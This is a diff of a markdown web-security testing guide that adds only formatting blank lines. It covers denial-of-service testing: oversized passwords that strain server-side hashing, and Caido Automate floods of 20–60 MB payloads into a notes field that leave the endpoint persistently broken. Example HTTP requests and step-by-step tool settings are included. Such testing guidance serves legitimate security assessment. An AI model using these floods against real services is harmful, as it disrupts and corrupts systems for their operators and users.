@@ -51,6 +51,7 @@ When server-side hashing function (bcrypt, PBKDF2, Argon2) receives long input (
 ### Example Requests and Responses
 
 **Normal registration request (baseline):**
+
 ```http
 POST /api/v1/register HTTP/1.1
 Host: target.example.com
@@ -60,6 +61,7 @@ username=testuser&password=NormalPassword123&email=test%40example.com
 ```
 
 **DoS request with oversized password:**
+
 ```http
 POST /api/v1/register HTTP/1.1
 Host: target.example.com
@@ -69,6 +71,7 @@ username=testuser&password=AAAAAAAAAA[...×100000...]&email=test%40example.com
 ```
 
 **Expected vulnerable response (arrives after significant delay):**
+
 ```http
 HTTP/1.1 500 Internal Server Error
 Content-Type: application/json
@@ -93,9 +96,11 @@ Some endpoints accept free-form parameters (notes, descriptions, metadata) persi
 5. Set attack type to **Battering Ram**.
 6. Disable **"Make unmodified base request"**.
 7. In **Payloads** tab, paste single large string (20–60 MB):
+
    ```
    AAAAAAAAAA[...repeated to 20–60 MB...]
    ```
+
 8. Set request count to ~10.
 9. Start attack. Monitor **Status** column — `500` responses indicate server failing.
 10. After all requests complete, attempt affected feature with normal request — confirm endpoint remains broken.
@@ -103,6 +108,7 @@ Some endpoints accept free-form parameters (notes, descriptions, metadata) persi
 ### Example Requests and Responses
 
 **Normal form submission:**
+
 ```http
 POST /api/v1/appointments/create HTTP/1.1
 Host: target.example.com
@@ -113,6 +119,7 @@ notes_for_customer=Please+bring+your+ID&appointment_date=2026-04-01
 ```
 
 **Caido Automate DoS attack request:**
+
 ```http
 POST /api/v1/appointments/create HTTP/1.1
 Host: target.example.com
@@ -123,6 +130,7 @@ notes_for_customer=§PAYLOAD§&appointment_date=2026-04-01
 ```
 
 **Automate payload configuration:**
+
 ```
 Attack type:  Battering Ram
 Payload type: Simple list
@@ -132,12 +140,14 @@ Request count: 10
 ```
 
 **Response during attack:**
+
 ```http
 HTTP/1.1 500 Internal Server Error
 {"error": "Internal server error"}
 ```
 
 **Response after attack (state corruption confirmed):**
+
 ```http
 HTTP/1.1 500 Internal Server Error
 {"error": "Internal server error"}
